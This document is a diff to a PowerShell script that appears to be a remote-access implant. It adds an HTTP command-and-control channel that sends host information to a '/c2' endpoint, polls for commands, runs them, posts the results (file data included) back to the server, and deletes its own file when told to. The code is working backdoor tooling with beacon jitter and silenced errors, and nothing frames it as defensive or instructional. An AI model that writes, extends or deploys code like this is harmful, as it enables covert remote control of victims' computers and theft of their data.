@@ -10,7 +10,8 @@ param(
     [int]$Port = 8443,
     [int]$Interval = 5,
     [int]$Jitter = 2,
-    [string]$SessionId = ""
+    [string]$SessionId = "",
+    [ValidateSet("Tcp","Http")][string]$Transport = "Tcp"
 )
 
 $ErrorActionPreference = "SilentlyContinue"
@@ -227,6 +228,44 @@ function Invoke-WtaCommand {
 }
 
 function Send-WtaFrame { param($Writer, $Object) $Writer.WriteLine((ConvertTo-WtaJson -Object $Object)); $Writer.Flush() }
+
+function Invoke-WtaHttpChannel {
+    $scheme = "http"; $portPart = ":$Port"
+    if ([int]$Port -eq 443) { $scheme = "https"; $portPart = "" }
+    $base = "${scheme}://$Server${portPart}/c2"
+    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+    while ($true) {
+        try {
+            $hello = @{ id = $script:WtaSession; info = (Get-WtaInfo) } | ConvertTo-Json -Compress -Depth 6
+            $null = Invoke-RestMethod -Method Post -Uri "$base/hello" -Body $hello -ContentType "application/json" -TimeoutSec 30
+            while ($true) {
+                $poll = Invoke-RestMethod -Uri "$base/poll?id=$([Uri]::EscapeDataString($script:WtaSession))" -TimeoutSec 40
+                $cmds = @()
+                if ($null -ne $poll -and $null -ne $poll.commands) { $cmds = @($poll.commands) }
+                if ($cmds.Count -eq 0) { continue }
+                foreach ($frame in $cmds) {
+                    if ($frame.channel -eq "close") { return }
+                    if ($frame.channel -ne "command") { continue }
+                    $res = Invoke-WtaCommand -Type ([string]$frame.type) -Arg ([string]$frame.arg)
+                    $payload = @{ session = $script:WtaSession; id = [string]$frame.id; ok = [bool]$res.ok; data = [string]$res.data }
+                    if ($res.ContainsKey("binary")) { $payload.binary = [bool]$res.binary }
+                    if ($res.ContainsKey("filename")) { $payload.filename = [string]$res.filename }
+                    $json = $payload | ConvertTo-Json -Compress -Depth 8
+                    $null = Invoke-RestMethod -Method Post -Uri "$base/result" -Body $json -ContentType "application/json" -TimeoutSec 30
+                    if ($res.ContainsKey("destruct") -and $res.destruct) { try { Remove-Item -LiteralPath $PSCommandPath -Force -ErrorAction SilentlyContinue } catch {} }
+                    if ($res.ContainsKey("exit") -and $res.exit) { return }
+                }
+            }
+        } catch {
+            Start-Sleep -Seconds 2
+        }
+    }
+}
+
+if ($Transport -eq "Http") {
+    Invoke-WtaHttpChannel
+    return
+}
 
 while ($true) {
     $client = $null
